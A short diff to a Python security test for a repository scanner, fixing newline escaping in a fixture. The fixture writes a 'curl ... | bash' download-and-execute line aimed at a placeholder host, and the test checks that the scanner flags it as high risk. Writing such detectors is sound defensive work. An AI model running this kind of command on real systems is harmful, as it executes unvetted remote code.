@@ -12,7 +12,7 @@ class RepositorySecurityTests(unittest.TestCase):
     def test_detects_download_pipe_shell(self):
         with tempfile.TemporaryDirectory() as directory:
             path = Path(directory) / "install.sh"
-            path.write_text("curl " + "https://example.invalid/install.sh" + " | bash\\n", encoding="utf-8")
+            path.write_text("curl " + "https://example.invalid/install.sh" + " | bash\n", encoding="utf-8")
             report = scan_repository(directory)
             self.assertEqual(report["verdict"], "high_risk")
             self.assertTrue(any(f["id"] == "download-and-execute" for f in report["findings"]))
